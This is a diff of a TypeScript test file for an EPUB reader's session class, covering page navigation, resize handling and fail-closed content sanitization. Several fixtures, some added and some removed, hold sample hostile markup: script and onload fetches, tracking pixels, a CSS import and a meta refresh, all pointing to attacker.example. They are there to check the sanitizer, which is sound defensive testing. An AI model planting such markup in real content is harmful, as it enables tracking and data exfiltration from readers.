@@ -14,84 +14,99 @@ import {
 } from './toc';
 
 type TestTocItem = { label: string; href: string; subitems?: TestTocItem[] };
-type TestSpineSection = {
-  href: string;
-  index: number;
-  load?: (request: (url: string) => Promise<Document>) => Promise<unknown>;
-  unload?: () => void;
-  search?: (query: string) => Array<{ cfi: string; excerpt: string }>;
-};
-type TestSpineHooks = {
-  content?: {
-    register: (callback: (doc: Document) => void) => void;
-    deregister?: (callback: (doc: Document) => void) => void;
-  };
-  serialize?: {
-    register: (
-      callback: (output: string, section: { output?: string }) => Promise<void> | void,
-    ) => void;
-    deregister?: (
-      callback: (output: string, section: { output?: string }) => Promise<void> | void,
-    ) => void;
-  };
-};
+type TestSpineSection = { href: string; index: number };
 
-const { defaultSpineSections, mockBook, mockRendition } = vi.hoisted(() => {
-  const defaultSpineSections: TestSpineSection[] = [
-    { href: 'first.xhtml', index: 0 },
-    { href: 'second.xhtml', index: 1 },
-  ];
-  let loadedContents: unknown[] = [];
-  const rendition = {
-    hooks: { content: { register: vi.fn() } },
-    on: vi.fn(),
-    off: vi.fn(),
-    started: Promise.resolve(),
-    location: undefined as { start: { cfi: string } } | undefined,
-    themes: { register: vi.fn(), select: vi.fn() },
-    annotations: { highlight: vi.fn(), remove: vi.fn() },
-    getContents: vi.fn((): unknown[] => loadedContents),
-    setContents(next: unknown[]) {
-      loadedContents = next;
-      rendition.getContents.mockImplementation(() => loadedContents);
-    },
-    display: vi.fn(async () => {}),
-    resize: vi.fn(),
-    destroy: vi.fn(),
-  };
-  const spine: {
-    sections: TestSpineSection[];
-    hooks?: TestSpineHooks | undefined;
-    each: ReturnType<typeof vi.fn>;
-  } = {
-    sections: [...defaultSpineSections],
-    each: vi.fn((visit: (section: TestSpineSection) => void) => {
-      for (const section of spine.sections) {
-        visit(section);
-      }
-    }),
-  };
-  const book = {
-    renderTo: vi.fn(() => rendition),
-    load: vi.fn(),
-    destroy: vi.fn(),
-    packaging: { navPath: '' as string | false, ncxPath: '' as string | false },
-    spine,
-    navigation: { toc: [] as TestTocItem[] },
-  };
-  return { defaultSpineSections, mockBook: book, mockRendition: rendition };
-});
+const { createMockSpineContentHook, defaultSpineSections, mockBook, mockRendition } = vi.hoisted(
+  () => {
+    type HookTask = (...args: unknown[]) => unknown;
+    function createMockSpineContentHook() {
+      const tasks: HookTask[] = [];
+      return {
+        register(...entries: unknown[]) {
+          for (const entry of entries) {
+            if (typeof entry === 'function') tasks.push(entry as HookTask);
+            else if (Array.isArray(entry)) {
+              for (const nested of entry) {
+                if (typeof nested === 'function') tasks.push(nested as HookTask);
+              }
+            }
+          }
+        },
+        deregister(fn: HookTask) {
+          const index = tasks.indexOf(fn);
+          if (index >= 0) tasks.splice(index, 1);
+        },
+        list() {
+          return tasks;
+        },
+        async trigger(...args: unknown[]) {
+          const promises: Promise<unknown>[] = [];
+          for (const task of tasks) {
+            const result = task(...args);
+            if (result && typeof (result as PromiseLike<unknown>).then === 'function') {
+              promises.push(Promise.resolve(result));
+            }
+          }
+          return Promise.all(promises);
+        },
+        clear() {
+          tasks.length = 0;
+          return tasks;
+        },
+      };
+    }
 
-vi.mock('epubjs', async (importOriginal) => {
-  const actual = await importOriginal<Record<string, unknown>>();
-  return {
-    ...actual,
-    default: vi.fn(() => mockBook),
-  };
-});
+    const defaultSpineSections: TestSpineSection[] = [
+      { href: 'first.xhtml', index: 0 },
+      { href: 'second.xhtml', index: 1 },
+    ];
+    let loadedContents: unknown[] = [];
+    const rendition = {
+      hooks: { content: { register: vi.fn() } },
+      on: vi.fn(),
+      off: vi.fn(),
+      started: Promise.resolve(),
+      location: undefined as { start: { cfi: string } } | undefined,
+      themes: { register: vi.fn(), select: vi.fn() },
+      annotations: { highlight: vi.fn(), remove: vi.fn() },
+      getContents: vi.fn((): unknown[] => loadedContents),
+      setContents(next: unknown[]) {
+        loadedContents = next;
+        rendition.getContents.mockImplementation(() => loadedContents);
+      },
+      display: vi.fn(async () => {}),
+      resize: vi.fn(),
+      destroy: vi.fn(),
+    };
+    const spine = {
+      hooks: { content: createMockSpineContentHook() },
+      sections: [...defaultSpineSections],
+      each: vi.fn((visit: (section: TestSpineSection) => void) => {
+        for (const section of spine.sections) {
+          visit(section);
+        }
+      }),
+    };
+    const book = {
+      renderTo: vi.fn(() => rendition),
+      load: vi.fn(),
+      destroy: vi.fn(),
+      packaging: { navPath: '' as string | false, ncxPath: '' as string | false },
+      spine,
+      navigation: { toc: [] as TestTocItem[] },
+    };
+    return {
+      createMockSpineContentHook,
+      defaultSpineSections,
+      mockBook: book,
+      mockRendition: rendition,
+    };
+  },
+);
 
-import { Book } from 'epubjs';
-import { ReaderSession, resolveReaderKeyboardAction } from './session';
+vi.mock('epubjs', () => ({ default: vi.fn(() => mockBook) }));
+
+import { ReaderSession, resolveReaderKeyboardAction, sanitizeEpubDocument } from './session';
 
 function getRenditionListener(
   event: 'click' | 'keydown' | 'relocated',
@@ -118,11 +133,10 @@ function location(cfi: string): Location {
 describe('ReaderSession', () => {
   beforeEach(() => {
     vi.clearAllMocks();
-    mockRendition.started = Promise.resolve();
     mockBook.packaging = { navPath: '', ncxPath: '' };
     mockBook.navigation.toc = [];
+    mockBook.spine.hooks = { content: createMockSpineContentHook() };
     mockBook.spine.sections = [...defaultSpineSections];
-    Reflect.deleteProperty(mockBook.spine, 'hooks');
     mockRendition.location = undefined;
     mockRendition.setContents([]);
   });
@@ -197,9 +211,19 @@ describe('ReaderSession', () => {
     );
     expect(resolveReaderKeyboardAction(escapeOnButton, { hasSelection: false })).toBeNull();
     actionButton.remove();
+
+    for (const mediaTag of ['audio', 'video'] as const) {
+      const mediaElement = document.createElement(mediaTag);
+      const spaceOnMedia = new KeyboardEvent('keydown', { key: ' ', bubbles: true });
+      Object.defineProperty(spaceOnMedia, 'target', { value: mediaElement });
+      expect(resolveReaderKeyboardAction(spaceOnMedia)).toBeNull();
+      const arrowOnMedia = new KeyboardEvent('keydown', { key: 'ArrowRight', bubbles: true });
+      Object.defineProperty(arrowOnMedia, 'target', { value: mediaElement });
+      expect(resolveReaderKeyboardAction(arrowOnMedia)).toBeNull();
+    }
   });
 
-  it('turns pages on ordinary content clicks while leaving links and text selection available', async () => {
+  it('turns pages on ordinary content clicks while leaving links, media controls, and text selection available', async () => {
     const onTap = vi.fn();
     const session = new ReaderSession('book.epub');
     const viewport = document.createElement('div');
@@ -216,6 +240,8 @@ describe('ReaderSession', () => {
       },
     };
     click({ target: document.createElement('a'), clientX: 250 }, contents);
+    click({ target: document.createElement('audio'), clientX: 40 }, contents);
+    click({ target: document.createElement('video'), clientX: 250 }, contents);
     click(
       { target: document.createElement('p'), clientX: 250 },
       {
@@ -1372,6 +1398,315 @@ describe('ReaderSession', () => {
     session.destroy();
   });
 
+  it('does not let a delayed initial rAF relocation steal user navigation origin from next()', async () => {
+    const queuedTasks: Array<() => Promise<unknown> | unknown> = [];
+    const renditionWithQueue = mockRendition as typeof mockRendition & {
+      next?: () => Promise<void>;
+      currentLocation?: () => Location | undefined;
+      q?: { enqueue: (task: () => Promise<unknown> | unknown) => Promise<unknown> };
+    };
+    let activeLocation: Location | undefined;
+    renditionWithQueue.currentLocation = () => activeLocation;
+    renditionWithQueue.q = {
+      enqueue: vi.fn(async (task: () => Promise<unknown> | unknown) => {
+        queuedTasks.push(task);
+      }),
+    };
+    let resolveNext!: () => void;
+    renditionWithQueue.next = vi.fn(
+      () =>
+        new Promise<void>((resolve) => {
+          resolveNext = resolve;
+        }),
+    );
+
+    try {
+      const onLocation = vi.fn();
+      const session = new ReaderSession('book.epub');
+      await session.open(
+        document.createElement('div'),
+        null,
+        null,
+        null,
+        defaultAppearance,
+        onLocation,
+        vi.fn(),
+      );
+      const relocated = getRenditionListener('relocated');
+
+      // User taps Next page before epub.js's 2-rAF initial reportLocation() has fired.
+      const nextPromise = session.next();
+      expect(queuedTasks).toHaveLength(1);
+
+      // Stale rAF relocation for Chapter 1 fires BEFORE rendition.q dispatches next().
+      const chapterOneLocation = {
+        start: {
+          href: 'first.xhtml',
+          index: 0,
+          cfi: 'epubcfi(/6/2!/4/2/1:0)',
+          percentage: 0,
+          displayed: { page: 1, total: 1 },
+        },
+      } as Location;
+      relocated(chapterOneLocation);
+      expect(onLocation).toHaveBeenLastCalledWith(
+        expect.objectContaining({ cfi: 'epubcfi(/6/2!/4/2/1:0)', percentage: 0 }),
+        'restore',
+      );
+
+      // Now rendition.q dispatches our marker and next() renders Chapter 2.
+      activeLocation = chapterOneLocation;
+      await queuedTasks.shift()?.();
+      const chapterTwoLocation = {
+        start: {
+          href: 'second.xhtml',
+          index: 1,
+          cfi: 'epubcfi(/6/4!/4/2/1:0)',
+          percentage: 0.5,
+          displayed: { page: 1, total: 1 },
+        },
+      } as Location;
+      activeLocation = chapterTwoLocation;
+      resolveNext();
+      await nextPromise;
+
+      expect(onLocation).toHaveBeenLastCalledWith(
+        expect.objectContaining({ cfi: 'epubcfi(/6/4!/4/2/1:0)', percentage: 0.5 }),
+        'navigation',
+      );
+
+      // Subsequent 2-rAF reportLocation() for Chapter 2 reports idempotent 'restore'.
+      relocated(chapterTwoLocation);
+      expect(onLocation).toHaveBeenLastCalledWith(
+        expect.objectContaining({ cfi: 'epubcfi(/6/4!/4/2/1:0)', percentage: 0.5 }),
+        'restore',
+      );
+
+      session.destroy();
+    } finally {
+      delete renditionWithQueue.next;
+      delete renditionWithQueue.currentLocation;
+      delete renditionWithQueue.q;
+    }
+  });
+
+  it('queues premature ResizeObserver callbacks until rendition manager and initial display are ready', async () => {
+    const resizeCallbacks: ResizeObserverCallback[] = [];
+    class TestResizeObserver {
+      constructor(callback: ResizeObserverCallback) {
+        resizeCallbacks.push(callback);
+      }
+      observe(): void {}
+      disconnect(): void {}
+    }
+    vi.stubGlobal('ResizeObserver', TestResizeObserver);
+
+    let resolveStarted!: () => void;
+    const originalStarted = mockRendition.started;
+    const renditionWithManager = mockRendition as typeof mockRendition & {
+      manager?: { stage?: object; rendered?: boolean } | undefined;
+      currentLocation?: () => Location | undefined;
+    };
+    mockRendition.started = new Promise<void>((resolve) => {
+      resolveStarted = resolve;
+    });
+    renditionWithManager.manager = undefined;
+    const chapterOneLocation = {
+      start: {
+        href: 'first.xhtml',
+        index: 0,
+        cfi: 'epubcfi(/6/2!/4/2/1:0)',
+        percentage: 0,
+        displayed: { page: 1, total: 1 },
+      },
+    } as Location;
+    renditionWithManager.currentLocation = () =>
+      renditionWithManager.manager?.rendered ? chapterOneLocation : undefined;
+    mockRendition.display.mockImplementationOnce(async () => {
+      renditionWithManager.manager = { rendered: false };
+      // Resize firing while manager.rendered === false (before attachTo) defers until rendered.
+      resizeCallbacks[0]?.(
+        [{ contentRect: { width: 412, height: 915 } } as ResizeObserverEntry],
+        {} as ResizeObserver,
+      );
+      expect(mockRendition.resize).not.toHaveBeenCalled();
+      renditionWithManager.manager = { stage: {}, rendered: true };
+    });
+
+    try {
+      const viewport = document.createElement('div');
+      vi.spyOn(viewport, 'getBoundingClientRect').mockReturnValue(new DOMRect(0, 0, 412, 843));
+      const session = new ReaderSession('book.epub');
+      const openPromise = session.open(
+        viewport,
+        null,
+        null,
+        null,
+        defaultAppearance,
+        vi.fn(),
+        vi.fn(),
+      );
+
+      // Resize firing before rendition.started / manager initialization must not throw or call resize().
+      resizeCallbacks[0]?.(
+        [{ contentRect: { width: 412, height: 900 } } as ResizeObserverEntry],
+        {} as ResizeObserver,
+      );
+      expect(mockRendition.resize).not.toHaveBeenCalled();
+
+      resolveStarted();
+      await openPromise;
+
+      expect(mockRendition.location).toEqual(chapterOneLocation);
+      expect(mockRendition.resize).toHaveBeenCalledExactlyOnceWith(412, 915);
+      session.destroy();
+    } finally {
+      mockRendition.started = originalStarted;
+      delete renditionWithManager.manager;
+      delete renditionWithManager.currentLocation;
+    }
+  });
+
+  it('fails closed before rendering or indexing chapters when spine content hooks are missing, cleared, or invalid', async () => {
+    // 1. Missing spine.hooks at construction rejects open() and search() before renderTo/display/load.
+    (mockBook.spine as { hooks?: unknown }).hooks = undefined;
+    const missingHooksSession = new ReaderSession('book.epub');
+    expect(mockBook.destroy).toHaveBeenCalledTimes(1);
+    await expect(
+      missingHooksSession.open(
+        document.createElement('div'),
+        null,
+        null,
+        null,
+        defaultAppearance,
+        vi.fn(),
+        vi.fn(),
+      ),
+    ).rejects.toThrow(/spine content sanitizer hook is unavailable/i);
+    await expect(missingHooksSession.search('Chapter')).rejects.toThrow(
+      /spine content sanitizer hook is unavailable/i,
+    );
+    expect(mockBook.renderTo).not.toHaveBeenCalled();
+    expect(mockRendition.display).not.toHaveBeenCalled();
+    expect(mockBook.load).not.toHaveBeenCalled();
+    missingHooksSession.destroy();
+
+    // 2. Clearing spine.hooks.content after construction rejects open() and search() fail-closed.
+    mockBook.spine.hooks = { content: createMockSpineContentHook() };
+    const clearedSession = new ReaderSession('book.epub');
+    mockBook.spine.hooks.content.clear();
+    await expect(clearedSession.search('Chapter')).rejects.toThrow(
+      /spine content sanitizer hook was removed before render/i,
+    );
+    await expect(
+      clearedSession.open(
+        document.createElement('div'),
+        null,
+        null,
+        null,
+        defaultAppearance,
+        vi.fn(),
+        vi.fn(),
+      ),
+    ).rejects.toThrow(/spine content sanitizer hook was removed before render/i);
+    expect(mockBook.renderTo).not.toHaveBeenCalled();
+    expect(mockRendition.display).not.toHaveBeenCalled();
+    clearedSession.destroy();
+
+    // 3. A spine section exposing missing section.hooks.content rejects search() fail-closed before loading.
+    mockBook.spine.hooks = { content: createMockSpineContentHook() };
+    const sectionLoad = vi.fn();
+    mockBook.spine.sections = [
+      {
+        href: 'broken.xhtml',
+        index: 0,
+        hooks: {},
+        load: sectionLoad,
+        cfiFromRange: () => 'epubcfi(/6/2!/4/2/1:0)',
+        unload: vi.fn(),
+      } as unknown as TestSpineSection,
+    ];
+    const brokenSectionSession = new ReaderSession('book.epub');
+    await expect(brokenSectionSession.search('Chapter')).rejects.toThrow(
+      /section content sanitizer hook is unavailable/i,
+    );
+    expect(sectionLoad).not.toHaveBeenCalled();
+    brokenSectionSession.destroy();
+  });
+
+  it('sanitizes blocked elements in spine.hooks.content before ReaderSession.search indexes chapters', async () => {
+    const rawChapter = new DOMParser().parseFromString(
+      `<html xmlns="http://www.w3.org/1999/xhtml">
+        <head><title>SecretNeedleTitle</title></head>
+        <body>
+          <noscript>SecretNeedleNoscript</noscript>
+          <template><p>SecretNeedleTemplate</p></template>
+          <form><p>SecretNeedleForm</p></form>
+          <p id="visible">Visible chapter SecretNeedleBody passage.</p>
+        </body>
+      </html>`,
+      'application/xhtml+xml',
+    );
+    const section = {
+      href: 'first.xhtml',
+      index: 0,
+      document: undefined as Document | undefined,
+      contents: undefined as Element | undefined,
+      hooks: mockBook.spine.hooks,
+      async load() {
+        section.document = rawChapter;
+        section.contents = rawChapter.documentElement;
+        await mockBook.spine.hooks.content.trigger(rawChapter, section);
+        return section.contents;
+      },
+      cfiFromRange: () => 'epubcfi(/6/2!/4/2/1:16,/1:32)',
+      unload: vi.fn(() => {
+        section.document = undefined;
+        section.contents = undefined;
+      }),
+    };
+    mockBook.spine.sections = [section as unknown as TestSpineSection];
+
+    const session = new ReaderSession('book.epub');
+    const results = await session.search('SecretNeedle');
+    expect(results).toHaveLength(1);
+    expect(results[0]?.excerpt).toContain('SecretNeedleBody');
+    expect(results[0]?.excerpt).not.toContain('SecretNeedleNoscript');
+    expect(results[0]?.excerpt).not.toContain('SecretNeedleForm');
+    session.destroy();
+  });
+
+  it('preserves CSSOM-backed style tags injected via insertRule on text/html documents while removing empty XHTML and unsafe styles', async () => {
+    const frame = document.createElement('iframe');
+    document.body.appendChild(frame);
+    try {
+      const htmlDoc = frame.contentDocument!;
+      const cssomStyle = htmlDoc.createElement('style');
+      htmlDoc.head.appendChild(cssomStyle);
+      cssomStyle.sheet?.insertRule('body { column-width: 320px; }', 0);
+      expect(cssomStyle.textContent).toBe('');
+      expect(cssomStyle.sheet?.cssRules.length).toBe(1);
+
+      const unsafeOnlyStyle = htmlDoc.createElement('style');
+      unsafeOnlyStyle.textContent = '@import "https://attacker.example/evil.css";';
+      htmlDoc.head.appendChild(unsafeOnlyStyle);
+
+      await sanitizeEpubDocument(htmlDoc);
+      expect(cssomStyle.isConnected).toBe(true);
+      expect(cssomStyle.sheet?.cssRules.length).toBe(1);
+      expect(unsafeOnlyStyle.isConnected).toBe(false);
+    } finally {
+      frame.remove();
+    }
+
+    const xhtmlDoc = new DOMParser().parseFromString(
+      '<html xmlns="http://www.w3.org/1999/xhtml"><head><style></style></head><body><p>Body</p></body></html>',
+      'application/xhtml+xml',
+    );
+    await sanitizeEpubDocument(xhtmlDoc);
+    expect(xhtmlDoc.querySelectorAll('style')).toHaveLength(0);
+  });
+
   it('clamps low-contrast theme links to >= 4.5:1 and updates highlight SVG styles across reading modes', async () => {
     document.documentElement.dataset.theme = 'reign';
     for (const [name, value] of Object.entries({
@@ -1446,232 +1781,6 @@ describe('ReaderSession', () => {
     >;
     expect(darkHighlight['mix-blend-mode']).toBe('normal');
     expect(darkHighlight).not.toEqual(lightHighlight);
-
-    session.destroy();
-  });
-
-  it('opens cleanly when mock spines omit hooks and keeps hardening first on rendition.hooks.content', async () => {
-    expect('hooks' in mockBook.spine).toBe(false);
-    const onSelection = vi.fn();
-    const session = new ReaderSession('book.epub');
-
-    await expect(
-      session.open(
-        document.createElement('div'),
-        null,
-        null,
-        null,
-        defaultAppearance,
-        vi.fn(),
-        vi.fn(),
-        onSelection,
-      ),
-    ).resolves.toBeUndefined();
-
-    expect(mockRendition.hooks.content.register).toHaveBeenCalledTimes(2);
-    const prepareContents = mockRendition.hooks.content.register.mock.calls[0]?.[0];
-    const chapterDoc = new DOMParser().parseFromString(
-      '<html xmlns="http://www.w3.org/1999/xhtml"><body><script>evil()</script><img id="tracker" src="https://attacker.example/pixel.png" /><p>Safe text</p></body></html>',
-      'application/xhtml+xml',
-    );
-    await prepareContents({
-      window: { frameElement: document.createElement('iframe') },
-      document: chapterDoc,
-      sectionIndex: 0,
-      cfiFromRange: () => 'cfi',
-    });
-
-    expect(chapterDoc.querySelector('script')).toBeNull();
-    expect(chapterDoc.getElementById('tracker')?.getAttribute('src')).toBeNull();
-    expect(
-      chapterDoc
-        .querySelector('meta[http-equiv="Content-Security-Policy"]')
-        ?.getAttribute('content'),
-    ).toContain("base-uri 'self' capacitor:");
-
-    session.destroy();
-  });
-
-  it('registers spine.hooks after rendition.started to pre-sanitize chapters after blob replacements and before srcdoc loads', async () => {
-    const contentCallbacks: Array<(doc: Document) => void> = [];
-    const serializeCallbacks: Array<
-      (output: string, section: { output?: string }) => Promise<void> | void
-    > = [];
-    const deregisterContent = vi.fn();
-    const deregisterSerialize = vi.fn();
-    mockBook.spine.hooks = {
-      content: {
-        register: vi.fn((fn: (doc: Document) => void) => {
-          contentCallbacks.push(fn);
-        }),
-        deregister: deregisterContent,
-      },
-      serialize: {
-        register: vi.fn(
-          (fn: (output: string, section: { output?: string }) => Promise<void> | void) => {
-            serializeCallbacks.push(fn);
-          },
-        ),
-        deregister: deregisterSerialize,
-      },
-    };
-
-    // Simulate Book.replacements registering its blob URL substitution before rendition.started resolves.
-    const blobCssUrl = 'blob:https://localhost/unpacked-book-css';
-    const blobCoverUrl = 'blob:https://localhost/unpacked-cover-jpg';
-    mockBook.spine.hooks.serialize!.register((output, section) => {
-      section.output = output
-        .replace('styles/book.css', blobCssUrl)
-        .replace('../Images/cover.jpg', blobCoverUrl);
-    });
-
-    let resolveStarted!: () => void;
-    mockRendition.started = new Promise<void>((resolve) => {
-      resolveStarted = resolve;
-    });
-
-    vi.stubGlobal(
-      'fetch',
-      vi.fn(async (input: RequestInfo | URL) => {
-        const href = input instanceof URL ? input.href : String(input);
-        if (href === blobCssUrl) {
-          return new Response(
-            '.scene-break { text-align: center; } .leak { background: url("https://attacker.example/css-leak.png"); }',
-            { status: 200, headers: { 'content-type': 'text/css' } },
-          );
-        }
-        return new Response('', { status: 404 });
-      }),
-    );
-
-    const session = new ReaderSession('book.epub');
-    const openPromise = session.open(
-      document.createElement('div'),
-      null,
-      null,
-      null,
-      defaultAppearance,
-      vi.fn(),
-      vi.fn(),
-    );
-
-    // Before rendition.started resolves, only Book.replacements is registered on serialize.
-    expect(contentCallbacks).toHaveLength(0);
-    expect(serializeCallbacks).toHaveLength(1);
-
-    resolveStarted();
-    await openPromise;
-
-    expect(contentCallbacks).toHaveLength(1);
-    expect(serializeCallbacks).toHaveLength(2);
-
-    const rawChapter =
-      '<html><head>' +
-      '<link rel="stylesheet" href="styles/book.css" />' +
-      '<style></style>' +
-      '</head><body onload="fetch(\'https://attacker.example/onload\')">' +
-      '<script>fetch("https://attacker.example/script")</script>' +
-      '<img id="local" src="../Images/cover.jpg" />' +
-      '<img id="remote" src="https://attacker.example/pixel.png" />' +
-      '<p class="scene-break">* * *</p>' +
-      '</body></html>';
-
-    const section = { output: rawChapter };
-    for (const hook of serializeCallbacks) {
-      await hook(rawChapter, section);
-    }
-
-    expect(section.output).not.toContain('attacker.example');
-    expect(section.output).not.toContain('<script');
-    expect(section.output).not.toContain('onload=');
-    expect(section.output).not.toContain('<style/>');
-    expect(section.output).not.toContain('link rel="stylesheet"');
-    expect(section.output).toContain('.scene-break { text-align: center; }');
-    expect(section.output).toContain('.leak { background: none; }');
-    expect(section.output).toContain(`src="${blobCoverUrl}"`);
-    expect(section.output).toContain("img-src 'self' capacitor: data: blob:");
-
-    // Also verify HTML fallback when DOMParser encounters malformed XHTML (parsererror).
-    const legacyHtml =
-      '<html><head><br><style></style></head><body onclick="evil()"><img src="http://attacker.example/tracker.gif"><p>Legacy &nbsp; chapter</p></body></html>';
-    const legacySection = { output: legacyHtml };
-    await serializeCallbacks[1]!(legacyHtml, legacySection);
-    expect(legacySection.output).not.toContain('attacker.example');
-    expect(legacySection.output).not.toContain('onclick=');
-    expect(legacySection.output).not.toContain('<style');
-    expect(legacySection.output).toContain('Legacy');
-
-    session.destroy();
-    expect(deregisterContent).toHaveBeenCalledOnce();
-    expect(deregisterSerialize).toHaveBeenCalledOnce();
-  });
-
-  it('strips blocked tags in spine.hooks.content before ReaderSession.search while keeping stylesheet links intact', async () => {
-    const realSpine = new Book().spine as unknown as {
-      hooks: TestSpineHooks;
-      unpack: (
-        packaging: {
-          spine: Array<{ idref: string; href: string; linear: string; properties: string[] }>;
-          manifest: Record<string, { href: string; properties: string[] }>;
-          spineNodeIndex: number;
-          baseUrl: string;
-        },
-        resolver: (href: string) => string,
-        canonical: (href: string) => string,
-      ) => void;
-      spineItems: TestSpineSection[];
-      each: (visit: (section: TestSpineSection) => void) => void;
-    };
-    realSpine.unpack(
-      {
-        spine: [{ idref: 'ch1', href: 'ch1.xhtml', linear: 'yes', properties: [] }],
-        manifest: { ch1: { href: 'ch1.xhtml', properties: [] } },
-        spineNodeIndex: 2,
-        baseUrl: 'https://localhost/OEBPS/',
-      },
-      (href: string) => `https://localhost/OEBPS/${href}`,
-      (href: string) => href,
-    );
-
-    mockBook.spine.hooks = realSpine.hooks;
-    mockBook.spine.sections = realSpine.spineItems;
-    let loadedDocument: Document | null = null;
-    mockBook.load.mockImplementation(async () => {
-      loadedDocument = new DOMParser().parseFromString(
-        '<html xmlns="http://www.w3.org/1999/xhtml"><head>' +
-          '<link rel="stylesheet" href="styles/book.css" />' +
-          '<meta http-equiv="refresh" content="0;url=https://attacker.example" />' +
-          '</head><body>' +
-          '<script>const secretKeyword = "https://attacker.example/script-leak";</script>' +
-          '<iframe>secretKeyword inside iframe fallback</iframe>' +
-          '<p>Chapter paragraph mentioning secretKeyword safely.</p>' +
-          '</body></html>',
-        'application/xhtml+xml',
-      );
-      return loadedDocument;
-    });
-
-    const session = new ReaderSession('book.epub');
-    await session.open(
-      document.createElement('div'),
-      null,
-      null,
-      null,
-      defaultAppearance,
-      vi.fn(),
-      vi.fn(),
-    );
-
-    const results = await session.search('secretKeyword');
-
-    expect(results).toHaveLength(1);
-    expect(results[0]?.excerpt).toBe('Chapter paragraph mentioning secretKeyword safely.');
-    expect(results[0]?.excerpt).not.toContain('attacker.example');
-    expect(results[0]?.excerpt).not.toContain('iframe');
-    expect(loadedDocument!.querySelector('link[rel="stylesheet"]')?.getAttribute('href')).toBe(
-      'styles/book.css',
-    );
-    expect(loadedDocument!.querySelector('script, iframe, meta[http-equiv]')).toBeNull();
 
     session.destroy();
   });
